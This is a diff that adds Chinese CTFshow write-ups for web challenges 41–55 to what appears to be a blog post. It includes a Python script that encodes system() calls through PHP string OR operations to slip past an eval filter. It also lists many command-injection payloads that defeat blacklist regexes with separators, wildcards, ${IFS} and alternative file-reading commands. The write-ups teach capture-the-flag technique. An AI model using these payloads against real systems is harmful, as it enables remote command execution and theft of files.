@@ -1,6 +1,6 @@
 ---
 title: "CTFshow-web入门"
-date: 2026-11-26
+date: 2026-12-15
 draft: false
 categories: ["web"]
 ---
@@ -612,6 +612,310 @@ data:<媒体类型>;base64,<编码后的内容>
 2. **按下回车**。
 
 3. **查看结果**：页面上会直接喷出 `flag.php` 的源代码（通常带有语法高亮）。
+
+### web41
+
+```php
+if(isset($_POST['c'])){
+    $c = $_POST['c'];
+if(!preg_match('/[0-9]|[a-z]|\^|\+|\~|\$|\[|\]|\{|\}|\&|\-/i', $c)){
+        eval("echo($c);");
+    }
+}else{
+    highlight_file(__FILE__);
+}
+```
+
+分析正则，它会匹配任意一个数字字符、小写字母、"^"、"+"、"~"、"$"、"["、"]"、"{"、"}"、"&" 或 "-"，并且在匹配时忽略大小写。可以说过滤了大部分绕过方式，但是还剩下"|"没有过滤。所以这道题的目的就是要我们使用ascii码为0-255中没有被过滤的字符进行或运算，从而得到被绕过的字符。
+
+首先对ascii从0-255所有字符中筛选出未被过滤的字符，然后两两进行或运算，存储结果。
+跟据题目要求，构造payload的原型，并将原型替换为或运算的结果
+使用POST请求发送c,获取flag
+
+```python
+import re
+import requests
+import urllib3
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+url="https://0da55410-d13d-4e2d-a976-418ee4981bb2.challenge.ctf.show"  #根据不同修改
+
+a=[]
+ans1=""
+ans2=""
+for i in range(0,256):
+    c=chr(i)
+    tmp = re.match(r'[0-9]|[a-z]|\^|\+|\~|\$|\[|\]|\{|\}|\&|\-',c, re.I)
+    if(tmp):
+        continue
+        #print(tmp.group(0))
+    else:
+        a.append(i)
+
+# eval("echo($c);");
+mya="system"  #函数名 这里修改！
+myb="ls"      #参数 
+def myfun(k,my):
+    global ans1
+    global ans2
+    for i in range (0,len(a)):
+        for j in range(i,len(a)):
+            if(a[i]|a[j]==ord(my[k])):
+                ans1+=chr(a[i])
+                ans2+=chr(a[j])
+                return;
+for k in range(0,len(mya)):
+    myfun(k,mya)
+data1="(\""+ans1+"\"|\""+ans2+"\")"
+ans1=""
+ans2=""
+for k in range(0,len(myb)):
+    myfun(k,myb)
+data2="(\""+ans1+"\"|\""+ans2+"\")"
+
+data={"c":data1+data2}
+r=requests.post(url=url,data=data,verify=False)
+print(r.text)
+```
+
+运行结果
+
+```python
+flag.php
+index.php
+index.php
+```
+
+将里面的ls改成cat flag.php再运行即可得到flag
+
+```python
+# ==================== 代码注释 ====================
+#
+# 1. 作用
+#    用允许使用的字符，通过 PHP 字符串按位或运算构造函数名和参数，
+#    尝试绕过禁止直接输入字母、数字的过滤规则。
+#    本例的目标调用是 system("ls")和system("cat flag.php")。
+#
+# 2. 可用字符集合 a
+#    遍历 0～255 对应的字符，使用正则排除数字、英文字母和指定符号，
+#    将剩余字符的编码存入列表 a。
+#    re.I 表示忽略大小写，因此大小写英文字母都会被排除。
+#    正则需要根据题目的服务端过滤规则修改。
+#
+# 3. 按位或原理
+#    PHP 中，两个字符串执行 | 运算，会对对应字节进行按位或。
+#    例如：
+#        "@" 的编码为 0x40，二进制为 01000000
+#        "/" 的编码为 0x2F，二进制为 00101111
+#        两者按位或得到           01101111，即字符 "o"
+#    因此，PHP 表达式 "@" | "/" 的结果是 "o"。
+#
+# 4. myfun(k, my)
+#    my 表示目标字符串，k 表示当前需要构造的字符位置。
+#    ord(my[k]) 获取目标字符的编码。
+#    函数从 a 中寻找两个编码，使 a[i] | a[j] 等于目标编码。
+#    找到后，将两个字符分别追加到 ans1 和 ans2。
+#    由于 x | y 等于 y | x，j 从 i 开始，避免重复搜索。
+#
+# 5. 构造函数名和参数
+#    mya 保存函数名 "system"，myb 保存参数 "ls/cat flag.php"。
+#    第一次循环构造函数名，生成 data1。
+#    清空 ans1、ans2 后，第二次循环构造参数，生成 data2。
+#    data1 和 data2 的形式都是：("字符串1"|"字符串2")。
+#
+# 6. 拼接载荷
+#    data1 + data2 是 Python 字符串拼接，结果形式为：
+#        ("编码串1"|"编码串2")("编码串3"|"编码串4")
+#    PHP 计算按位或表达式后，得到类似：
+#        ("system")("ls/cat flag.php")
+#    在支持这种表达式调用形式的 PHP 执行上下文中，可调用对应函数。
+#
+# 7. 发送请求
+#    data 将载荷放入表单参数 c，通过 POST 提交给目标地址。
+#    verify=False 关闭 HTTPS 证书校验。
+#    disable_warnings() 隐藏关闭证书校验产生的警告。
+#    print(r.text) 输出服务器返回的响应内容。
+#
+# 8. 注意事项
+#    能否成功取决于服务端如何执行参数 c、过滤规则和 PHP 环境。
+#    如果某个目标字符找不到对应组合，原代码不会报错，会生成缺字的载荷。
+#    原代码也没有处理双引号、反斜杠等字符的 PHP 字符串转义。
+#    载荷末尾是否需要分号，需要根据服务端的代码拼接方式判断。
+```
+
+### web42
+
+```php
+if(isset($_GET['c'])){
+    $c=$_GET['c'];
+    system($c." >/dev/null 2>&1");
+}else{
+    highlight_file(__FILE__);
+}
+```
+
+将 get 请求传递的 c 的内容与后面内容进行拼接后作为 system  函数的参数；
+
+`>/dev/null 2>&1` 是 Linux / Shell 里的重定向写法，作用：**把标准输出、标准错误全部丢掉，不打印任何信息**。所以没有回显，需要用分隔命令将命令分隔开
+
+```
+分隔命令：
+;	//分号应该是最好理解的
+|	//只执行后面那条命令
+||	//只执行前面那条命令
+&	//两条命令都会执行
+&&	//两条命令都会执行
+```
+
+（1）使用分号 ;
+
+（2）使用逻辑或 ||
+
+（3）使用 && 或者 &      注：&需要url编码
+
+Payload：`?c=cat flag.php;`
+
+### web43
+
+```php
+if(isset($_GET['c'])){
+    $c=$_GET['c'];
+    if(!preg_match("/\;|cat/i", $c)){
+        system($c." >/dev/null 2>&1");
+    }
+}else{
+    highlight_file(__FILE__);
+}
+```
+
+这题开始增加了黑名单了，过滤了分号可以用||绕过，cat则可以换一种查看文件的命令，或者使用引号等方式绕过
+
+Payload：`?c=tac flag.php||`
+
+### web44
+
+开始过滤flag关键词了，这里可以用单引号、通配符等方法绕过
+
+Payload：`?c=tac fla*||`
+
+### web45
+
+这里开始过滤空格了，可以用空格绕过
+
+```
+<
+<>	//需要写的权限
+$
+{IFS}
+$IFS$9
+%20
+%09
+%3c
+A=$'cat\x20flag'&&$A
+A=$'cat\x09flag'&&$A
+```
+
+Payload：`?c=tac%09fla?????||`
+
+### web46
+
+过滤了数字推测可能是限制使用编码绕过，过滤了$可以限制比较多，以及通配符\*，但是还有?
+
+Payload：`?c=tac%09fla??php||`
+
+### web47
+
+```php
+if(!preg_match("/\;|cat|flag| |[0-9]|\\$|\*|more|less|head|sort|tail/i", $c))
+```
+
+新添加了一些查看文件的命令进黑名单，但是tac还是可以用的
+
+Payload同46
+
+### web48
+
+```php
+if(!preg_match("/\;|cat|flag| |[0-9]|\\$|\*|more|less|head|sort|tail|sed|cut|awk|strings|od|curl|\`/i", $c))
+```
+
+Payload同46
+
+### web49
+
+Payload同46
+
+### web50
+
+```php
+if(!preg_match("/\;|cat|flag| |[0-9]|\\$|\*|more|less|head|sort|tail|sed|cut|awk|strings|od|curl|\`|\%|\x09|\x26/i", $c))
+```
+
+过滤了%和09，不能用原来的payload，不过换种空格绕过方式即可
+
+Payload`?c=tac<>fla%27%27g.php||`
+
+### web51
+
+过滤了tac，换一个nl
+
+Payload`?c=nl<fl''ag.php||`
+
+### web52
+
+多过滤了 “ > ” 与 “ < ”
+
+用 ${IFS} 绕过
+
+Payload`?c=nl${IFS}fla''g||`
+
+### web53
+
+Payload同52
+
+### web54
+
+```php
+ if(isset($_GET['c'])){
+    $c=$_GET['c'];
+    if(!preg_match("/\;|.*c.*a.*t.*|.*f.*l.*a.*g.*| |[0-9]|\*|.*m.*o.*r.*e.*|.*w.*g.*e.*t.*|.*l.*e.*s.*s.*|.*h.*e.*a.*d.*|.*s.*o.*r.*t.*|.*t.*a.*i.*l.*|.*s.*e.*d.*|.*c.*u.*t.*|.*t.*a.*c.*|.*a.*w.*k.*|.*s.*t.*r.*i.*n.*g.*s.*|.*o.*d.*|.*c.*u.*r.*l.*|.*n.*l.*|.*s.*c.*p.*|.*r.*m.*|\`|\%|\x09|\x26|\>|\</i", $c)){
+        system($c);
+    }
+}else{
+    highlight_file(__FILE__);
+}
+```
+
+1.?c=/bin/?at${IFS}f???.php
+
+Linux 的很多命令存放在 /bin/ 目录下，且可以通过绝对路径来使用，而且支持通配符。
+
+/bin/cat,cat命令在/bin目录下
+
+2.?c=vi${IFS}f???.php
+
+vi没有被禁
+
+### web55
+
+```php
+if(isset($_GET['c'])){
+    $c=$_GET['c'];
+    if(!preg_match("/\;|[a-z]|\`|\%|\x09|\x26|\>|\</i", $c)){
+        system($c);
+    }
+}else{
+    highlight_file(__FILE__);
+} 
+```
+
+字母全部被过滤
+
+正常的命令为`/bin/base64 flag.php`
+过滤了字母后用`?`匹配
+payload`c=/???/????64 ????????`
+
+base64解密即得到flag
 
 ## 文件包含
 
